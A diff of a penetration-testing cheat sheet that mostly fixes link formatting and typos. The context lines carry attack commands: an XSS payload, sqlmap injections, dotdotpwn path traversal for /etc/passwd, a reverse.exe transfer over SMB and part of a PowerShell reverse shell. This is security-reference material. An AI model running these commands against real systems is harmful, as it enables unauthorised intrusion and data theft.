-<img src="[https://github.com/favicon.ico](https://github.com/favicon.ico)" onload="alert(1)">
+<img src="https://github.com/favicon.ico" onload="alert(1)">
 ```
 
 Hosting JavaScript on [Pastebin](https://pastebin.com) won't work because Pastebin always returns `text/plain` content type.
@@ -3035,11 +3076,11 @@ Inject a [simple PHP web shell](https://github.com/kraloveckey/ghostpack-binarie
 Inject SQL code into request parameters:
 
 ```shell
-sqlmap -a -u [somesite.com/index.php?username=test&password=test](https://somesite.com/index.php?username=test&password=test)
+sqlmap -a -u somesite.com/index.php?username=test&password=test
 
-sqlmap -a -u [somesite.com/index.php](https://somesite.com/index.php) --data username=test&password=test
+sqlmap -a -u somesite.com/index.php --data username=test&password=test
 
-sqlmap -a -u [somesite.com/index.php](https://somesite.com/index.php) --data username=test&password=test -p password
+sqlmap -a -u somesite.com/index.php --data username=test&password=test -p password
 ```
 
 Check the site for SQL injection via the `list[fullordering]` parameter using the most aggressive settings, and if a vulnerability is found, extract the list of databases:
@@ -3048,10 +3089,11 @@ Check the site for SQL injection via the `list[fullordering]` parameter using th
 sqlmap -u "http://<host>/index.php?option=com_fields&view=fields&layout=modal&list[fullordering]=updatexml" --risk=3 --level=5 --random-agent --dbs -p list[fullordering]
 ```
 
-Check SQL Injection in `nagions`:
+Check SQL Injection in `Nagios`:
 
 ```shell
 sqlmap -u "https://<host>//nagiosxi/admin/banner_message-ajaxhelper.php?action=acknowledge_banner_message&id=3&token=1ec86e6d63a7db533923217f3db57a35a244e800" --level 5 --risk 3 -p id
+```
 
 Pull nagios the database:
 
@@ -3091,7 +3133,7 @@ dotdotpwn -q -m http -S -o windows -f /windows/win.ini -k mci -h somesite.com
 
 dotdotpwn -q -m http -o unix -f /etc/passwd -k root -h somesite.com
 
-dotdotpwn -q -m http-url -o unix -f /etc/hosts -k localhost -u '[https://somesite.com/index.php?file=TRAVERSAL](https://somesite.com/index.php?file=TRAVERSAL)'
+dotdotpwn -q -m http-url -o unix -f /etc/hosts -k localhost -u 'https://somesite.com/index.php?file=TRAVERSAL'
 ```
 
 Try to prepend a protocol such as `file://`, `gopher://`, `dict://`, `php://`, `jar://`, `ftp://`, `tftp://`, etc., to the file path; e.g, `file://TRAVERSAL`.
@@ -3461,7 +3503,7 @@ Port Forwarding:
 
 ---
 
-#### Transfering Files Windows
+#### Transferring Files Windows
 
 **[`^        back to top        ^`](#overview)**
 
@@ -3495,7 +3537,7 @@ python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali .
 copy \\10.10.10.10\kali\reverse.exe C:\PrivEsc\reverse.exe
 ```
 
-#### Transfering Files Linux
+#### Transferring Files Linux
 
 **[`^        back to top        ^`](#overview)**
 
@@ -4168,7 +4210,7 @@ $client = New-Object System.Net.Sockets.TCPClient("<host>",4445);$stream = $clie
 > [!TIP]
 > 1. Google a hash or use [examples](https://hashcat.net/wiki/doku.php?id=example_hashes) before trying to crack it because you might save yourself a lot of time and trouble.
 >
-> 2. Use [Google Dorks](#google-dorks), [Chad](#chad), or [FOCA](#foca) to find and download files, and within the files' metadata, domain usernames to brute force.
+> 2. Use [Google Dorks](#google-dorks), [Chad](#chad), or [FOCA](#foca-fingerprinting-organizations-with-collected-archives) to find and download files, and within the files' metadata, domain usernames to brute force.
 >
 > 3. Keep in mind that you might lockout people's accounts.
 >
@@ -5017,13 +5059,13 @@ Here you can find a bunch of random stuff.
 Download a file:
 
 ```shell
-curl [somesite.com/somefile.txt](https://somesite.com/somefile.txt) -o somefile.txt
+curl somesite.com/somefile.txt -o somefile.txt
 ```
 
 Upload a file:
 
 ```shell
-curl [somesite.com/uploads/](https://somesite.com/uploads/) -T somefile.txt
+curl somesite.com/uploads/ -T somefile.txt
 ```
 
 | Option | Description |
@@ -5171,9 +5213,9 @@ Host: url
 Response:
 
 ```shell
-nc [www.bla.com](https://www.bla.com).br 80
+nc www.bla.com.br 80
 HEAD / HTTP/1.0
-Host: [www.bla.com](https://www.bla.com).br
+Host: www.bla.com.br
 ```
 
 ---
@@ -5185,7 +5227,7 @@ Host: [www.bla.com](https://www.bla.com).br
 If this site uses https you need to use openssl:
 
 ```shell
-openssl s_client -quiet [www.bla.com](https://www.bla.com).br:443
+openssl s_client -quiet www.bla.com.br:443
 ```
 
 ---
